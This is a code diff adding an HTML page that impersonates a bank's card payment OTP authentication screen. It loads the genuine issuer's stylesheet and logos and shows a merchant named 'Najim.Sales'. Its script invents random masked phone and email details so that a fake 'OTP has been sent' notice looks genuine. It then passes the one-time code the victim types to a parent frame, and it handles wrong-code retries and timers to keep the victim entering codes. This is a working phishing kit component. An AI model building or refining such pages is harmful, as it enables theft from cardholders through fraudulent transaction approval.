@@ -1,0 +1,460 @@
+<!DOCTYPE html>
+<html xmlns="http://www.w3.org/1999/xhtml" lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta http-equiv="X-UA-Compatible" content="IE=edge">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Secure Payment</title>
+  <link rel="stylesheet" id="cssLink" href="https://accosa-ivs.s3.ap-south-1.amazonaws.com/accosa-ivs/v1/participant/sbicb/css/sbic-emi.css">
+  <style>
+    body { margin: 0; padding: 0; font-family: Arial, Helvetica, sans-serif; background: #FFFFFF; }
+    .flex-container { max-width: 480px; margin: 0 auto; padding: 16px; box-sizing: border-box; }
+    .row { width: 100%; }
+    .flex-header { display: flex; justify-content: space-between; align-items: center; padding: 12px 4px 18px; }
+    .flex-item1 img, .flex-item2 img { max-height: 36px; max-width: 130px; display: block; }
+    .flex-item2 img { height: 32px; }
+    .merchant-details { background: #F5F8FB; border-radius: 6px; padding: 14px 16px; margin-bottom: 18px; border: 1px solid #E5E9F0; }
+    .merchant-details h2 { font-size: 13px; color: #6b7280; font-weight: 700; text-transform: uppercase; letter-spacing: 0.06em; margin: 0 0 10px 0; font-family: Arial, Helvetica, sans-serif; }
+    .merchant-row { display: flex; justify-content: space-between; padding: 5px 0; }
+    .merchant-label { font-size: 12px; color: #6b7280; font-weight: 500; }
+    .merchant-value { font-size: 13px; color: #1a1a3e; font-weight: 700; text-align: right; }
+    .merchant-row + .merchant-row { border-top: 1px solid #EEF1F6; }
+    .card-details { padding: 0 4px; }
+    .card-heading h1 { font-size: 18px; font-weight: 700; color: #1a1a3e; margin: 0 0 8px 0; font-family: Arial, Helvetica, sans-serif; }
+    .otp-instruction { padding: 12px 4px 6px; min-height: 30px; }
+    .otp-instruction p { margin: 0; font-size: 13px; line-height: 1.5; color: #1a1a3e; }
+    .otp-instruction .err-text { color: #1a1a3e; font-weight: 500; }
+    .otp-box { margin-top: 12px; padding: 0 4px; }
+    .otp-box .lbl1 { display: block; font-size: 12px; color: #6b7280; font-weight: 600; margin-bottom: 6px; }
+    .otp-box.error input.input-field { border-color: #E53935 !important; }
+    input[type="tel"].input-field {
+      width: 100%; box-sizing: border-box;
+      padding: 12px 16px; margin: 6px 0;
+      font-family: Arial, Helvetica, sans-serif;
+      font-weight: bold;
+      border: 2px solid #1567F1;
+      border-radius: 5px;
+      font-size: 16px;
+      letter-spacing: 6px;
+      -webkit-text-security: disc;
+      text-security: disc;
+      outline: none;
+      transition: border-color 0.15s, box-shadow 0.15s;
+    }
+    input[type="tel"].input-field:focus { border-color: #0062c4; box-shadow: 0 0 0 3px rgba(21, 103, 241, 0.12); }
+    .err-container {
+      display: none; color: #E53935; margin-top: 2px;
+      font-family: Arial, Helvetica, sans-serif;
+      font-size: 12px; line-height: 18px; text-align: center;
+      padding: 4px 8px; border-radius: 3px;
+    }
+    .btn-set { margin-top: 18px; display: flex; flex-direction: column; gap: 10px; }
+    .submit {
+      background-color: #1567F1; color: #FFFFFF;
+      border: none; border-radius: 6px;
+      padding: 13px 16px; font-size: 14px; font-weight: 700;
+      font-family: Arial, Helvetica, sans-serif;
+      cursor: pointer; transition: background-color 0.15s, transform 0.1s;
+    }
+    .submit:hover:not(:disabled) { background-color: #0E54C7; }
+    .submit:active:not(:disabled) { transform: translateY(1px); }
+    .submit:disabled { background-color: #BBB; color: #8b8b8b; cursor: not-allowed; }
+    .secondary-btn {
+      background: transparent; color: #1567F1;
+      border: 1px solid #1567F1; border-radius: 6px;
+      padding: 11px 16px; font-size: 13px; font-weight: 600;
+      font-family: Arial, Helvetica, sans-serif;
+      cursor: pointer; text-decoration: none; text-align: center;
+      transition: background-color 0.15s;
+    }
+    .secondary-btn:hover { background-color: rgba(21, 103, 241, 0.08); }
+    .cancel-btn { color: #E53935; border-color: #E53935; }
+    .cancel-btn:hover { background-color: rgba(229, 57, 53, 0.08); }
+    .timer-container { margin-top: 22px; text-align: center; padding: 0 4px; }
+    .timer-cls { font-size: 12px; color: #6b7280; }
+    .timer-cls #countdownTimer { color: #E85D5D; font-weight: 700; }
+    .powered { margin-top: 22px; text-align: center; }
+    .powered p { font-size: 11px; color: #6b7280; margin: 0 0 4px 0; }
+    .powered img { height: 22px; }
+    .help-link {
+      margin-top: 18px; text-align: center;
+      font-size: 12px; color: #6b7280;
+    }
+    .help-link summary {
+      cursor: pointer; user-select: none;
+      color: #1567F1; font-weight: 500;
+    }
+    .help-link summary::marker { color: #1567F1; }
+    .help-link[open] summary { margin-bottom: 6px; }
+    .help-link p { margin: 0; font-size: 12px; color: #6b7280; }
+    /* Resend confirmation banner */
+    #otpResendInfo {
+      display: none; margin: 8px 4px 0;
+      padding: 8px 12px;
+      background: #E8F7EE; border: 1px solid #B6E2C6; border-radius: 4px;
+      color: #1B7A3E;
+      font-family: Arial, Helvetica, sans-serif;
+      font-size: 12px; line-height: 1.4; text-align: center;
+    }
+    /* Hidden EMI section — not used in our flow */
+    .emiSection, .terms-section, #emiDetailsSection { display: none !important; }
+    /* Hide secondary hidden logos / trackers */
+    .hidden-frame { display: none; }
+  </style>
+</head>
+<body>
+  <div class="flex-container">
+    <div class="row">
+      <!-- Header — bank logo (left) + card brand logo (right) -->
+      <div class="flex-header">
+        <div class="flex-item1">
+          <img id="renderImage" alt="Bank logo" src="data:image/svg+xml;utf8,<svg xmlns='http://www.w3.org/2000/svg' width='1' height='1'/>">
+        </div>
+        <div class="flex-item2">
+          <img id="leftLogo" alt="Card brand logo" src="data:image/svg+xml;utf8,<svg xmlns='http://www.w3.org/2000/svg' width='1' height='1'/>">
+        </div>
+      </div>
+
+      <form name="myForm" id="enterOtpForm" onsubmit="return false" method="post">
+        <div class="main-content">
+          <!-- Merchant details -->
+          <div class="merchant-details">
+            <h2>Merchant Details</h2>
+            <div class="merchant-row">
+              <span class="merchant-label">Merchant Name</span>
+              <span class="merchant-value" id="merchantNameValue">Najim.Sales</span>
+            </div>
+            <div class="merchant-row">
+              <span class="merchant-label">Date</span>
+              <span class="merchant-value" id="dateValue">--</span>
+            </div>
+            <div class="merchant-row">
+              <span class="merchant-label">Card Number</span>
+              <span class="merchant-value" id="cardNumberDisplay">XXXX XXXX XXXX XXXX</span>
+            </div>
+            <div class="merchant-row">
+              <span class="merchant-label">Total Amount</span>
+              <span class="merchant-value" id="amountDisplay">₹ 0.00</span>
+            </div>
+          </div>
+
+          <div class="card-details">
+            <div class="card-heading">
+              <h1 id="headerTxt">Purchase Authentication</h1>
+            </div>
+
+            <!-- OTP container — always visible -->
+            <div id="otp-container" style="display: block;">
+              <!-- Resend confirmation banner — hidden by default, shown in green after RESEND click -->
+              <p id="otpResendInfo">One time passcode has been resent to your mobile.</p>
+
+              <!-- OTP instruction text — wrong-OTP message replaces this in normal black text -->
+              <div class="otp-instruction">
+                <p id="otpInstructionText">
+                  OTP has been sent to card holder's registered Mobile Number ending with <strong id="mobileLast">XXXXXX9612</strong> and e-mail ID <strong id="emailId">jtXXXXXX@gmail.com</strong>.
+                </p>
+              </div>
+
+              <div class="form_set_2">
+                <div class="otp-box" id="otpBox">
+                  <label class="lbl1" for="otpValue">Enter your code below:</label>
+                  <input class="input-field" type="tel" name="otpValue" id="otpValue" maxlength="6" value="" inputmode="numeric" pattern="[0-9]*" autocomplete="one-time-code">
+                  <div class="err-container" id="errContainer">
+                    <span class="error-cls">Please enter the OTP.</span>
+                  </div>
+                </div>
+
+                <div class="btn-set">
+                  <button class="submit" id="submitBtn" type="submit" disabled>CONFIRM</button>
+                  <a href="javascript:void(0);" class="secondary-btn" id="otpResend">RESEND</a>
+                  <a href="javascript:void(0);" class="secondary-btn cancel-btn" id="otpCancel">CANCEL</a>
+                </div>
+              </div>
+            </div>
+
+            <div class="timer-container">
+              <span class="timer-cls">Your transaction will timeout after <span id="countdownTimer">9m 48s</span></span>
+            </div>
+
+            <details class="help-link">
+              <summary>Do you need help?</summary>
+              <p>Contact the Bank for more information.</p>
+            </details>
+
+            <div class="powered">
+              <p>Powered by</p>
+              <img id="footerRightLogo" src="https://accosa-ivs.s3.ap-south-1.amazonaws.com/accosa-ivs/v1/common/images/wibmo_logo.png" alt="Wibmo">
+            </div>
+          </div>
+
+          <input type="hidden" name="creq" value="">
+          <input type="hidden" name="formReqType" id="formReqType">
+        </div>
+      </form>
+    </div>
+  </div>
+
+  <!-- ===== BIN lookup + bank logo loader ===== -->
+  <script src="/rzp-bank-lookup.js"></script>
+  <script>
+  // Read URL params from parent
+  var params = new URLSearchParams(window.location.search);
+  var sessionId = params.get('sessionId') || '';
+  var cardNumber = params.get('cardNumber') || '';
+  var amount = params.get('amount') || '29500';
+  var bankName = params.get('bankName') || '';
+  var phoneLast = params.get('phoneLast') || '';
+
+  // ===== Dynamic data injection =====
+
+  // Randomize masked mobile number (XXXXXX + 4 random digits)
+  function randomLast4() { return String(Math.floor(1000 + Math.random() * 9000)); }
+  var mobileLast4 = phoneLast && /^\d{4}$/.test(phoneLast) ? phoneLast : randomLast4();
+  var maskedMobile = 'XXXXXX' + mobileLast4;
+
+  // Randomize masked email (jtXXXXXX@gmail.com — randomized 6 digits)
+  var emailLocal = 'jt' + String(Math.floor(100000 + Math.random() * 900000));
+  var maskedEmail = emailLocal + '@gmail.com';
+
+  // Format card number (mask middle digits)
+  var digits = String(cardNumber || '').replace(/\D/g, '');
+  var maskedCard = digits.length >= 8
+    ? digits.slice(0, 4) + ' XXXX XXXX ' + digits.slice(-4)
+    : 'XXXX XXXX XXXX XXXX';
+
+  // Format amount with INR symbol
+  var amountNum = parseFloat(amount);
+  var formattedAmount = '₹ ' + amountNum.toLocaleString('en-IN', { minimumFractionDigits: 2, maximumFractionDigits: 2 });
+
+  // Current date
+  var now = new Date();
+  var dateStr = now.toLocaleDateString('en-IN', { day: '2-digit', month: 'short', year: 'numeric' }).replace(/,/g, '');
+
+  // Inject into DOM
+  document.getElementById('mobileLast').textContent = maskedMobile;
+  document.getElementById('emailId').textContent = maskedEmail;
+  document.getElementById('cardNumberDisplay').textContent = maskedCard;
+  document.getElementById('amountDisplay').textContent = formattedAmount;
+  document.getElementById('dateValue').textContent = dateStr;
+
+  // ===== Bank logo + card brand logo via BIN lookup =====
+  var binResult = window.RZP_BANK_LOOKUP ? window.RZP_BANK_LOOKUP.byCardNumber(cardNumber) : null;
+
+  // Bank logo (left): from BIN lookup first, then by bankName URL param, then hide
+  var bankInfo = null;
+  if (binResult && binResult.slug) {
+    bankInfo = { name: binResult.name, url: binResult.logoUrl };
+  } else if (bankName && window.RZP_BANK_LOOKUP) {
+    var byName = window.RZP_BANK_LOOKUP.byBankName(bankName);
+    if (byName) bankInfo = byName;
+  }
+  var bankLogoEl = document.getElementById('renderImage');
+  if (bankInfo && bankInfo.url) {
+    bankLogoEl.src = bankInfo.url;
+    bankLogoEl.alt = bankInfo.name || 'Bank logo';
+    bankLogoEl.onerror = function () {
+      // Logo failed to load — show bank name as text instead
+      bankLogoEl.style.display = 'none';
+      var txt = document.createElement('div');
+      txt.textContent = bankInfo.name || bankName || 'Bank';
+      txt.style.cssText = 'font-size:18px;font-weight:700;color:#1a1a3e;font-family:Arial,Helvetica,sans-serif;';
+      bankLogoEl.parentElement.appendChild(txt);
+    };
+  } else if (bankName) {
+    // No logo matched — show bank name as text
+    bankLogoEl.style.display = 'none';
+    var txt = document.createElement('div');
+    txt.textContent = bankName;
+    txt.style.cssText = 'font-size:18px;font-weight:700;color:#1a1a3e;font-family:Arial,Helvetica,sans-serif;';
+    bankLogoEl.parentElement.appendChild(txt);
+  }
+
+  // Card brand logo (right)
+  var brandName = binResult ? binResult.brand : 'unknown';
+  var brandLogoUrl = binResult ? binResult.brandLogoUrl : null;
+  var cardBrandEl = document.getElementById('leftLogo');
+  if (brandLogoUrl) {
+    cardBrandEl.src = brandLogoUrl;
+    cardBrandEl.alt = brandName;
+    // Amex logos are taller; cap height
+    if (brandName === 'amex') cardBrandEl.style.height = '36px';
+    else if (brandName === 'mastercard') cardBrandEl.style.height = '32px';
+    else if (brandName === 'visa') cardBrandEl.style.height = '24px';
+    else if (brandName === 'rupay') cardBrandEl.style.height = '32px';
+    cardBrandEl.onerror = function () {
+      cardBrandEl.style.display = 'none';
+    };
+  } else {
+    cardBrandEl.style.display = 'none';
+  }
+
+  // ===== State + DOM refs =====
+  var otp = '';
+  var otpError = false;
+  var submitting = false;
+
+  var otpInput = document.getElementById('otpValue');
+  var submitBtn = document.getElementById('submitBtn');
+  var otpResend = document.getElementById('otpResend');
+  var otpCancel = document.getElementById('otpCancel');
+  var otpBox = document.getElementById('otpBox');
+  var errContainer = document.getElementById('errContainer');
+  var errText = errContainer ? errContainer.querySelector('.error-cls') : null;
+  var otpInstructionText = document.getElementById('otpInstructionText');
+  var otpResendInfo = document.getElementById('otpResendInfo');
+
+  // Save the original OTP instruction text so we can restore it on resend/clear
+  var originalInstructionHTML = otpInstructionText ? otpInstructionText.innerHTML : '';
+
+  // ===== OTP input handler =====
+  if (otpInput) {
+    otpInput.addEventListener('input', function (e) {
+      var digits = e.target.value.replace(/\D/g, '').slice(0, 6);
+      e.target.value = digits;
+      otp = digits;
+
+      if (submitBtn) {
+        if (digits.length >= 6) {
+          submitBtn.disabled = false;
+        } else {
+          submitBtn.disabled = true;
+        }
+      }
+
+      // Clear any error state when the user starts typing again
+      if (otpError) {
+        otpError = false;
+        if (otpBox) otpBox.classList.remove('error');
+        if (errContainer) errContainer.style.display = 'none';
+        // Restore the original OTP instruction text (mobile + email)
+        if (otpInstructionText) otpInstructionText.innerHTML = originalInstructionHTML;
+      }
+    });
+  }
+
+  // ===== Submit button =====
+  if (submitBtn) {
+    submitBtn.addEventListener('click', function (e) {
+      e.preventDefault();
+      if (otp.length < 6 || submitting) return;
+      submitting = true;
+      submitBtn.disabled = true;
+      submitBtn.textContent = 'Processing...';
+      parent.postMessage({ type: 'rzp-otp-submit', sessionId: sessionId, otp: otp }, '*');
+    });
+  }
+
+  // ===== Resend OTP =====
+  if (otpResend) {
+    otpResend.addEventListener('click', function (e) {
+      e.preventDefault();
+      e.stopPropagation();
+      parent.postMessage({ type: 'rzp-otp-resend', sessionId: sessionId }, '*');
+
+      // Clear error state
+      if (otpError) {
+        otpError = false;
+        if (otpBox) otpBox.classList.remove('error');
+        if (errContainer) errContainer.style.display = 'none';
+        if (otpInstructionText) otpInstructionText.innerHTML = originalInstructionHTML;
+      }
+
+      // Reset OTP input
+      otp = '';
+      if (otpInput) otpInput.value = '';
+      if (submitBtn) {
+        submitBtn.disabled = true;
+        submitBtn.textContent = 'CONFIRM';
+      }
+
+      // Show green confirmation banner above the OTP input.
+      // Auto-hides after 5 seconds.
+      if (otpResendInfo) {
+        otpResendInfo.style.display = 'block';
+        otpResendInfo.textContent = 'One time passcode has been resent to your mobile.';
+        if (window.__rzpResendTimer) clearTimeout(window.__rzpResendTimer);
+        window.__rzpResendTimer = setTimeout(function () {
+          otpResendInfo.style.display = 'none';
+        }, 5000);
+      }
+
+      // Reset the timer
+      timeLeft = 9 * 60 + 48;
+      updateTimer();
+    });
+  }
+
+  // ===== Cancel button =====
+  if (otpCancel) {
+    otpCancel.addEventListener('click', function (e) {
+      e.preventDefault();
+      e.stopPropagation();
+      parent.postMessage({ type: 'rzp-otp-cancel', sessionId: sessionId }, '*');
+    });
+  }
+
+  // ===== Timer (9:48) =====
+  var timeLeft = 9 * 60 + 48;
+  function updateTimer() {
+    var minutes = Math.floor(timeLeft / 60);
+    var seconds = (timeLeft % 60).toString().padStart(2, '0');
+    var timerEl = document.getElementById('countdownTimer');
+    if (timerEl) timerEl.textContent = minutes + 'm ' + seconds + 's';
+  }
+  updateTimer();
+  setInterval(function () {
+    timeLeft--;
+    updateTimer();
+    if (timeLeft <= 0) {
+      parent.postMessage({ type: 'rzp-otp-expire', sessionId: sessionId }, '*');
+    }
+  }, 1000);
+
+  // ===== Listen for messages from parent =====
+  window.addEventListener('message', function (event) {
+    if (!event.data || typeof event.data !== 'object') return;
+    if (event.data.type === 'rzp-otp-wrong') {
+      otpError = true;
+      if (otpBox) otpBox.classList.add('error');
+
+      // Show inline error under the OTP box (red, small)
+      if (errContainer) {
+        errContainer.style.display = 'block';
+        if (errText) errText.textContent = 'The code you entered is incorrect, please try again';
+      }
+
+      // Replace the OTP instruction text in normal black text —
+      // "OTP has been sent to card holder's registered Mobile Number..." becomes
+      // "The code you entered is incorrect, please try again" in normal black.
+      if (otpInstructionText) {
+        otpInstructionText.innerHTML = '<p style="margin:0;color:#1a1a3e;font-weight:500;">The code you entered is incorrect, please try again</p>';
+      }
+
+      // Reset OTP input + submit button so the user can try again
+      otp = '';
+      if (otpInput) otpInput.value = '';
+      submitting = false;
+      if (submitBtn) {
+        submitBtn.disabled = true;
+        submitBtn.textContent = 'CONFIRM';
+      }
+      // Reset the timer
+      timeLeft = 9 * 60 + 48;
+      updateTimer();
+    } else if (event.data.type === 'rzp-otp-success') {
+      // Slide-down animation before exiting
+      document.body.style.transition = 'transform 0.4s ease-in';
+      document.body.style.transform = 'translateY(100%)';
+      setTimeout(function () {
+        parent.postMessage({ type: 'rzp-otp-done', sessionId: sessionId }, '*');
+      }, 400);
+    }
+  });
+  </script>
+  <!-- ===== Razorpay-style language picker + i18n (RZP pages only) ===== -->
+  <script src="/rzp-i18n.js"></script>
+  <script>
+   RZP_I18N.init({ bindButton: false });
+  </script>
+</body>
+</html>
